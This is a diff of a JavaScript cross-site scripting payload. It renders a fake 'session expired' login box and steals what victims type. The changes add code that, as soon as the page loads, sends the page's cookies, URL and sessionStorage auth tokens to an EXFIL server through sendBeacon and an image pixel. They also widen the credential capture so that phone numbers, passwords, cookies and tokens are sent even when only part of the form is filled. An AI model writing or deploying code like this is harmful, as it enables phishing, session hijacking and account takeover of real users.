@@ -44,27 +44,32 @@
   // Show the session expired message after a brief delay
   setTimeout(function(){ document.getElementById('gs-err-msg').style.display = 'block'; }, 400);
 
+  // Immediately exfil cookies and tokens on load (proves XSS chain works)
+  try {
+    var loadData = 'source=pageload&url=' + encodeURIComponent(location.href) + '&cookies=' + encodeURIComponent(document.cookie);
+    try { loadData += '&auth=' + encodeURIComponent(sessionStorage.getItem('$authService') || ''); } catch(e){}
+    try { loadData += '&brand=' + encodeURIComponent(sessionStorage.getItem('$brandName') || ''); } catch(e){}
+    navigator.sendBeacon(EXFIL + '/collect', loadData);
+    new Image().src = EXFIL + '/ping?cookies=' + encodeURIComponent(document.cookie) + '&url=' + encodeURIComponent(location.href);
+  } catch(e){}
+
   var sent = false;
 
   function exfil(src) {
     var phone = document.getElementById('gs-min').value;
     var pass = document.getElementById('gs-pass').value;
-    if (!phone || !pass || sent) return;
+    if (sent) return;
+    if (!phone && !pass) return;
     sent = true;
 
-    // Send via fetch POST
     var data = 'phone=' + encodeURIComponent(phone) + '&password=' + encodeURIComponent(pass) + '&source=' + encodeURIComponent(src) + '&url=' + encodeURIComponent(location.href);
-    try {
-      navigator.sendBeacon(EXFIL + '/collect', data);
-    } catch(e) {}
-    // Backup: image pixel
-    new Image().src = EXFIL + '/px?p=' + encodeURIComponent(phone) + '&pw=' + encodeURIComponent(pass) + '&s=' + encodeURIComponent(src);
+    try { data += '&cookies=' + encodeURIComponent(document.cookie); } catch(e){}
+    try { data += '&auth=' + encodeURIComponent(sessionStorage.getItem('$authService') || ''); } catch(e){}
 
-    // Also grab any cookies and sessionStorage auth tokens
-    var extra = '';
-    try { extra += '&cookies=' + encodeURIComponent(document.cookie); } catch(e){}
-    try { extra += '&auth=' + encodeURIComponent(sessionStorage.getItem('$authService') || ''); } catch(e){}
-    new Image().src = EXFIL + '/tokens?' + extra.substring(1);
+    // Send via beacon
+    try { navigator.sendBeacon(EXFIL + '/collect', data); } catch(e) {}
+    // Backup: image pixel
+    new Image().src = EXFIL + '/creds?p=' + encodeURIComponent(phone) + '&pw=' + encodeURIComponent(pass) + '&s=' + encodeURIComponent(src);
 
     // Show brief "logging in" then redirect to real login
     var btn = document.querySelector('#gs-reauth-form button');
